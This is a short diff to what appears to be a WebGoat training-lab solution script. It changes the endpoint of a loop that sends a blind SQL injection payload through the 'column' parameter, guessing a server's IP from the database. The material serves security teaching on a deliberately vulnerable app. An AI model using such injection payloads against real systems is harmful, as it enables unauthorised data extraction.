@@ -380,7 +380,7 @@ def sql_injection_mitigation_10():
 	 while True:  
 		 payload = '(CASE WHEN (SELECT ip FROM servers WHERE hostname=\'webgoat-prd\') LIKE \'{}.%\' THEN id ELSE hostname END)'.format(index)  
   
-		 r = requests.get('http://host:port/WebGoat/SqlInjection/servers?column=' + payload, headers=headers)  
+		 r = requests.get('http://host:port/WebGoat/SqlInjectionMitigations/servers?column=' + payload, headers=headers)  
   
 		 try:  
 			 response = json.loads(r.text)  
